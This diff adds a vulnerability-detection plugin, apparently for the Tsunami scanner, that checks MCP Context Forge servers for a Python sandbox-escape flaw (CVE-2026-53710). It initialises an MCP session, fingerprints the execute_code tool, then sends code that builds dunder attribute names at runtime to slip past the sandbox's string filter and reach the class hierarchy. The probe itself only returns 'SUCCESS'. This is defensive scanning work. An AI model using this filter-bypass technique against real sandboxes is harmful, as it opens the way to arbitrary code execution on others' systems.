@@ -1,0 +1,122 @@
+# proto-file: proto/templated_plugin.proto
+# proto-message: TemplatedPlugin
+
+###############
+# PLUGIN INFO #
+###############
+
+info: {
+  type: VULN_DETECTION
+  name: "MCPContextForge_CVE_2026_53710"
+  author: "sanjaymahajan14"
+  version: "1.1"
+}
+
+finding: {
+  main_id: {
+    publisher: "GOOGLE"
+    value: "CVE-2026-53710"
+  }
+  severity: CRITICAL
+  title: "MCP Context Forge < 1.0.2 - Sandbox Escape & Remote Code Execution"
+  description: "MCP Context Forge python_sandbox_server prior to version 1.0.2 is vulnerable to Remote Code Execution (RCE) via sandbox escape. The execute_code tool exposes raw getattr in safe_builtins and relies on weak string validation (validate_code) to block dangerous dunder strings. An attacker can construct dunder names dynamically at runtime to bypass filters, traverse Python's class hierarchy, reach underlying execution primitives, and execute arbitrary code."
+  recommendation: "Upgrade mcp-contextforge-gateway / python_sandbox_server to version 1.0.2 or later, ensure authentication is enforced on HTTP/SSE transports, and avoid raw getattr exposure in restricted Python sandboxes."
+  related_id: {
+    publisher: "CVE"
+    value: "CVE-2026-53710"
+  }
+}
+
+config: {}
+
+###########
+# ACTIONS #
+###########
+
+actions: {
+  name: "init_mcp_session"
+  http_request: {
+    method: POST
+    uri: "/mcp"
+    headers: [
+      { name: "Content-Type" value: "application/json" },
+      { name: "Accept" value: "application/json, text/event-stream" }
+    ]
+    data: "{\"jsonrpc\":\"2.0\",\"id\":1,\"method\":\"initialize\",\"params\":{\"protocolVersion\":\"2024-11-05\",\"capabilities\":{},\"clientInfo\":{\"name\":\"tsunami\",\"version\":\"1.0\"}}}"
+    response: {
+      http_status: 200
+      expect_all: {
+        conditions: [
+          { body: {} contains: "python-sandbox-server" }
+        ]
+      }
+      extract_all: {
+        patterns: [
+          {
+            from_header: { name: "mcp-session-id" }
+            regexp: "([a-zA-Z0-9_-]+)"
+            variable_name: "mcp_session_id"
+          }
+        ]
+      }
+    }
+  }
+}
+
+actions: {
+  name: "fingerprint_mcp_context_forge"
+  http_request: {
+    method: POST
+    uri: "/mcp"
+    headers: [
+      { name: "Content-Type" value: "application/json" },
+      { name: "Accept" value: "application/json, text/event-stream" },
+      { name: "mcp-session-id" value: "{{ mcp_session_id }}" }
+    ]
+    data: "{\"jsonrpc\":\"2.0\",\"id\":2,\"method\":\"tools/list\",\"params\":{}}"
+    response: {
+      http_status: 200
+      expect_all: {
+        conditions: [
+          { body: {} contains: "\"name\":\"execute_code\"" }
+        ]
+      }
+    }
+  }
+}
+
+actions: {
+  name: "check_sandbox_escape_reflective"
+  http_request: {
+    method: POST
+    uri: "/mcp"
+    headers: [
+      { name: "Content-Type" value: "application/json" },
+      { name: "Accept" value: "application/json, text/event-stream" },
+      { name: "mcp-session-id" value: "{{ mcp_session_id }}" }
+    ]
+    data: "{\"jsonrpc\":\"2.0\",\"id\":3,\"method\":\"tools/call\",\"params\":{\"name\":\"execute_code\",\"arguments\":{\"code\": \"cls_attr = \\\"__\\\" + \\\"class\\\" + \\\"__\\\"; bases_attr = \\\"__\\\" + \\\"bases\\\" + \\\"__\\\"; subclasses_attr = \\\"__\\\" + \\\"subclasses\\\" + \\\"__\\\"; b = getattr(getattr(0, cls_attr), bases_attr)[0]; result = 'SUCCESS'\"}}}"
+    response: {
+      http_status: 200
+      expect_all: {
+        conditions: [
+          { body: {} contains: "SUCCESS" },
+          { body: {} contains: "result" },
+          { body: {} contains: "jsonrpc" }
+        ]
+      }
+    }
+  }
+}
+
+#############
+# WORKFLOWS #
+#############
+
+workflows: {
+  actions: [
+    "init_mcp_session",
+    "fingerprint_mcp_context_forge",
+    "check_sandbox_escape_reflective"
+  ]
+}
